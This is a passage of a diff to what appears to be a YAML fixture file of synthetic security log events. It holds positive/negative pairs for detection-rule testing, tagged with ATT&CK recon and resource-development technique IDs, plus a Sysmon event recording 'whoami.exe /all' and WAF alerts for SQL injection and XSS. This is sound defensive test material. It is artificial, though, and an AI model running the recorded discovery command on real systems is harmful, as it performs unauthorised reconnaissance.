+    log: CTI_RESDEV_ALERT compromise_botnet=true technique=T1584.005 feed=alienvault-otx
+  phase3.6128.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6129.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_web_service=true technique=T1584.006 feed=alienvault-otx
+  phase3.6129.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6130.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_serverless=true technique=T1584.007 feed=alienvault-otx
+  phase3.6130.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6131.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT establish_accounts=true technique=T1585 feed=alienvault-otx
+  phase3.6131.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6132.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT establish_social_acct=true technique=T1585.001 feed=alienvault-otx
+  phase3.6132.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6133.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT establish_email_acct=true technique=T1585.002 feed=alienvault-otx
+  phase3.6133.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6134.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT establish_cloud_acct=true technique=T1585.003 feed=alienvault-otx
+  phase3.6134.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6135.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_accounts=true technique=T1586 feed=alienvault-otx
+  phase3.6135.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6136.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_social_acct=true technique=T1586.001 feed=alienvault-otx
+  phase3.6136.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6137.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_email_acct=true technique=T1586.002 feed=alienvault-otx
+  phase3.6137.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6138.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT compromise_cloud_acct=true technique=T1586.003 feed=alienvault-otx
+  phase3.6138.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6139.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT develop_capabilities=true technique=T1587 feed=alienvault-otx
+  phase3.6139.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6140.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT develop_malware=true technique=T1587.001 feed=alienvault-otx
+  phase3.6140.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6141.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT develop_codesign_cert=true technique=T1587.002 feed=alienvault-otx
+  phase3.6141.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6142.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT develop_digital_cert=true technique=T1587.003 feed=alienvault-otx
+  phase3.6142.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6143.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT develop_exploits=true technique=T1587.004 feed=alienvault-otx
+  phase3.6143.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6144.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_capabilities=true technique=T1588 feed=alienvault-otx
+  phase3.6144.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6145.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_malware=true technique=T1588.001 feed=alienvault-otx
+  phase3.6145.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6146.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_tool=true technique=T1588.002 feed=alienvault-otx
+  phase3.6146.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6147.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_codesign_cert=true technique=T1588.003 feed=alienvault-otx
+  phase3.6147.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6148.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_digital_cert=true technique=T1588.004 feed=alienvault-otx
+  phase3.6148.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6149.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_exploits=true technique=T1588.005 feed=alienvault-otx
+  phase3.6149.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6150.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT obtain_vulnerabilities=true technique=T1588.006 feed=alienvault-otx
+  phase3.6150.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6151.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT stage_capabilities=true technique=T1608 feed=alienvault-otx
+  phase3.6151.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6152.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT stage_upload_tool=true technique=T1608.002 feed=alienvault-otx
+  phase3.6152.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6153.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT stage_install_cert=true technique=T1608.003 feed=alienvault-otx
+  phase3.6153.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6154.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RESDEV_ALERT acquire_access_broker=true technique=T1650 feed=alienvault-otx
+  phase3.6154.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6155.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT closed_source_intel=true technique=T1597 feed=alienvault-otx
+  phase3.6155.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6156.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT ti_vendor_leak_hit=true technique=T1597.001 feed=alienvault-otx
+  phase3.6156.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6157.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT purchased_tech_data=true technique=T1597.002 feed=alienvault-otx
+  phase3.6157.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6158.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT victim_network_recon=true technique=T1590 feed=shodan
+  phase3.6158.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6159.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT network_trust_enum=true technique=T1590.003 feed=shodan
+  phase3.6159.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6160.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT network_topology_enum=true technique=T1590.004 feed=shodan
+  phase3.6160.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6161.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT victim_host_recon=true technique=T1592 feed=shodan
+  phase3.6161.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6162.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT host_hardware_enum=true technique=T1592.001 feed=shodan
+  phase3.6162.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6163.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT open_tech_db_query=true technique=T1596 feed=shodan
+  phase3.6163.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6164.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT victim_identity_leak=true technique=T1589 feed=urlscan
+  phase3.6164.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6165.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT victim_org_recon=true technique=T1591 feed=urlscan
+  phase3.6165.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6166.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT business_tempo_enum=true technique=T1591.003 feed=urlscan
+  phase3.6166.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6167.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT org_roles_scrape=true technique=T1591.004 feed=urlscan
+  phase3.6167.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6168.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT open_website_osint=true technique=T1593 feed=urlscan
+  phase3.6168.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6169.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT social_media_osint=true technique=T1593.001 feed=urlscan
+  phase3.6169.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6170.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: CTI_RECON_ALERT phishing_for_info=true technique=T1598 feed=urlscan
+  phase3.6170.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cti-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6171.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: voip-pbx
+    log: VOIP_FRAUD_ALERT vishing_initial_access=true caller=+1-555-0199
+  phase3.6171.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: voip-pbx
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6172.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: voip-pbx
+    log: VOIP_FRAUD_ALERT vishing_info_gather=true caller=+1-555-0199
+  phase3.6172.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: voip-pbx
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.5604.whoami_positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '1'
+    EventData:
+      Image: C:\Windows\System32\whoami.exe
+      CommandLine: whoami.exe /all
+    Message: Sanitized synthetic Windows event for rule fixture.
   web.5213.positive:
     synthetic: true
     source_type: web_server
@@ -9093,3 +11823,21 @@ events:
       SubjectUserName: LAB\analyst
 
       '
+  phase3.6200.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    event_type: modsec_waf_alert
+    log: MODSEC_WAF_ALERT runtime_tamper=true rules=942100,942490 msg=SQL Injection Attack Detected via libinjection
+  phase3.6200.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    event_type: modsec_waf_alert
+    log: MODSEC_WAF_ALERT runtime_tamper=true rules=941100,930120 msg=XSS and URI restriction alert
